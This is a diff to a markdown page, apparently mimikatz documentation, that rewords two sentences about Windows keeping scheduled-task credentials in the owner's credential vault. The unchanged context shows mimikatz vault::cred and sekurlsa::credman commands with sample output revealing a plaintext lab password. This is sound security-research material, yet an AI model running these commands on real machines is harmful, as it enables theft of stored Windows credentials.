@@ -3,7 +3,7 @@ There are somes ways to get scheduled tasks passwords
 ## The bonus part
 > yes, in first
 
-Just after task creation, Windows will keep **a copy of the credential in the task owner credentials vault**
+Just after task creation, Windows will keep **a copy of the task credential in the owner credentials vault**
 ```
 mimikatz # vault::cred
 TargetName : LAB\admin / <NULL>
@@ -16,7 +16,7 @@ Credential : waza1234/a
 Attributes : 0
 ```
 Don't ask me why, I don't know :)  
-But if you know, have an idea, please, poke me! (maybe avoid asking credentials when the owner makes modifications?)  
+But if you know, have an idea, please, poke me! (maybe to avoid asking credentials again when the owner makes modifications?)  
 And of course, as it just has been used to create the task, `sekurlsa::credman` (or `::logonpasswords`) exposes it:
 ```
 Authentication Id : 0 ; 183160 (00000000:0002cb78)
